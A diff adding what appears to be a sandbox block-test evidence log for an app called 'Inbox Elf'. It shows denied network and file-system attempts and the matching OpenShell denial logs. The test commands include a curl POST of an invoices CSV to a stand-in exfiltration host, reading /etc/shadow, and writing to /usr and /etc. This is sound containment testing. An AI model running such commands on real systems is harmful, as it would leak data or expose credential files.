@@ -1,0 +1,115 @@
+# Inbox Elf - OpenShell block tests (2026-12-19 22:28:28)
+# sandbox: oc-4dw03tub3zhqkv2q   policy: config/sandbox-policy.yaml (network_policies: {} = deny all egress)
+
+$ curl -sS -m 8 https://example.com
+  [1. HTTP(S) to an external domain]
+  > curl: (7) Failed to connect to example.com port 443 after 3 ms: Couldn't connect to server
+  exit=7
+
+$ curl -sS -m 8 -X POST -d @/sandbox/data/invoices.csv https://exfil-collector.test/upload
+  [2. exfiltration POST to an attacker host]
+  > curl: (7) Failed to connect to exfil-collector.test port 443 after 1 ms: Couldn't connect to server
+  exit=7
+
+$ python3 -c "import smtplib; smtplib.SMTP('smtp.example.com',25,timeout=6)"
+  [3. SMTP to an external host (port 25)]
+  > Traceback (most recent call last):
+  >   File "<string>", line 1, in <module>
+  >   File "/usr/lib/python3.12/smtplib.py", line 255, in __init__
+  >     (code, msg) = self.connect(host, port)
+  >                   ^^^^^^^^^^^^^^^^^^^^^^^^
+  >   File "/usr/lib/python3.12/smtplib.py", line 341, in connect
+  >     self.sock = self._get_socket(host, port, self.timeout)
+  >                 ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  >   File "/usr/lib/python3.12/smtplib.py", line 312, in _get_socket
+  >     return socket.create_connection((host, port), timeout,
+  >            ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  >   File "/usr/lib/python3.12/socket.py", line 852, in create_connection
+  >     raise exceptions[0]
+  >   File "/usr/lib/python3.12/socket.py", line 837, in create_connection
+  >     sock.connect(sa)
+  > PermissionError: [Errno 13] Permission denied
+  exit=1
+
+$ python3 -c "import smtplib; smtplib.SMTP('smtp.example.net',587,timeout=6)"
+  [4. SMTP submission to an external host (port 587)]
+  > Traceback (most recent call last):
+  >   File "<string>", line 1, in <module>
+  >   File "/usr/lib/python3.12/smtplib.py", line 255, in __init__
+  >     (code, msg) = self.connect(host, port)
+  >                   ^^^^^^^^^^^^^^^^^^^^^^^^
+  >   File "/usr/lib/python3.12/smtplib.py", line 341, in connect
+  >     self.sock = self._get_socket(host, port, self.timeout)
+  >                 ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  >   File "/usr/lib/python3.12/smtplib.py", line 312, in _get_socket
+  >     return socket.create_connection((host, port), timeout,
+  >            ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  >   File "/usr/lib/python3.12/socket.py", line 852, in create_connection
+  >     raise exceptions[0]
+  >   File "/usr/lib/python3.12/socket.py", line 837, in create_connection
+  >     sock.connect(sa)
+  > PermissionError: [Errno 13] Permission denied
+  exit=1
+
+$ python3 -c "import socket; socket.create_connection(('93.184.216.34',443),timeout=6)"
+  [5. raw TCP to a public IP]
+  > Traceback (most recent call last):
+  >   File "<string>", line 1, in <module>
+  >   File "/usr/lib/python3.12/socket.py", line 852, in create_connection
+  >     raise exceptions[0]
+  >   File "/usr/lib/python3.12/socket.py", line 837, in create_connection
+  >     sock.connect(sa)
+  > PermissionError: [Errno 13] Permission denied
+  exit=1
+
+$ cat /etc/shadow
+  [6. read a file outside the workspace (/etc/shadow)]
+  > cat: /etc/shadow: Permission denied
+  exit=1
+
+$ ls -l /var/lib/dpkg/status; cat /var/lib/dpkg/status | head -1
+  [6b. read a WORLD-READABLE file outside the allowed paths (Landlock, not Unix permissions)]
+  > -rw-r--r-- 1 root root 117840 Dec 19 21:00 /var/lib/dpkg/status
+  > cat: /var/lib/dpkg/status: Permission denied
+  exit=0
+
+$ ls -la /root
+  [7. list another home directory (/root)]
+  > ls: cannot open directory '/root': Permission denied
+  exit=2
+
+$ ls /Users
+  [8. read the host user's files (/Users)]
+  > ls: cannot access '/Users': No such file or directory
+  exit=2
+
+$ touch /usr/pwned /etc/pwned
+  [9. write outside the workspace (/usr, /etc)]
+  > touch: cannot touch '/usr/pwned': Permission denied
+  > touch: cannot touch '/etc/pwned': Permission denied
+  exit=1
+
+$ echo ok > /sandbox/.write-test && cat /sandbox/.write-test && rm /sandbox/.write-test
+  [10. control: write INSIDE the workspace is allowed]
+  > ok
+  exit=0
+
+################ OpenShell sandbox log (denials) ################
+[1797715708] [sandbox] [OCSF ] [ocsf] NET:REFUSE [MED] DENIED example.com [reason:policy_dns_ineligible]
+[1797715708] [sandbox] [WARN ] [openshell_supervisor_network::proxy] Denied staged transparent connection destination=198.18.0.2:443 reason=network connections not allowed by policy
+[1797715708] [sandbox] [OCSF ] [ocsf] NET:OPEN [MED] DENIED /usr/bin/curl(661) -> example.com:443 [policy:- engine:opa] [reason:transparent_tcp_policy_denied]
+[1797715708] [sandbox] [OCSF ] [ocsf] NET:REFUSE [MED] DENIED exfil-collector.test [reason:policy_dns_ineligible]
+[1797715708] [sandbox] [WARN ] [openshell_supervisor_network::proxy] Denied staged transparent connection destination=198.18.0.3:443 reason=network connections not allowed by policy
+[1797715708] [sandbox] [OCSF ] [ocsf] NET:OPEN [MED] DENIED /usr/bin/curl(669) -> exfil-collector.test:443 [policy:- engine:opa] [reason:transparent_tcp_policy_denied]
+[1797715708] [sandbox] [OCSF ] [ocsf] NET:REFUSE [MED] DENIED smtp.example.com [reason:policy_dns_ineligible]
+[1797715708] [sandbox] [WARN ] [openshell_supervisor_network::proxy] Denied staged transparent connection destination=198.18.0.4:25 reason=network connections not allowed by policy
+[1797715708] [sandbox] [OCSF ] [ocsf] NET:OPEN [MED] DENIED /usr/bin/python3.12(676) -> smtp.example.com:25 [policy:- engine:opa] [reason:transparent_tcp_policy_denied]
+[1797715708] [sandbox] [OCSF ] [ocsf] NET:REFUSE [MED] DENIED smtp.example.net [reason:policy_dns_ineligible]
+[1797715708] [sandbox] [WARN ] [openshell_supervisor_network::proxy] Denied staged transparent connection destination=198.18.0.5:587 reason=network connections not allowed by policy
+[1797715708] [sandbox] [OCSF ] [ocsf] NET:OPEN [MED] DENIED /usr/bin/python3.12(682) -> smtp.example.net:587 [policy:- engine:opa] [reason:transparent_tcp_policy_denied]
+[1797715709] [sandbox] [WARN ] [openshell_supervisor_network::proxy] Denied staged transparent connection destination=93.184.216.34:443 reason=network connections not allowed by policy
+[1797715709] [sandbox] [OCSF ] [ocsf] NET:OPEN [MED] DENIED /usr/bin/python3.12(688) -> 93.184.216.34:443 [policy:- engine:opa] [reason:transparent_tcp_policy_denied]
+
+NOTE: file-system denials (tests 6-9) are enforced by the kernel (Landlock + Unix permissions) and return EACCES; this OpenShell version
+      emits OCSF log lines for network denials only. Test 6b proves Landlock: the file is world-readable (-rw-r--r--) yet cannot be opened.
+saved to evidence/block-tests-20261219-222828.txt
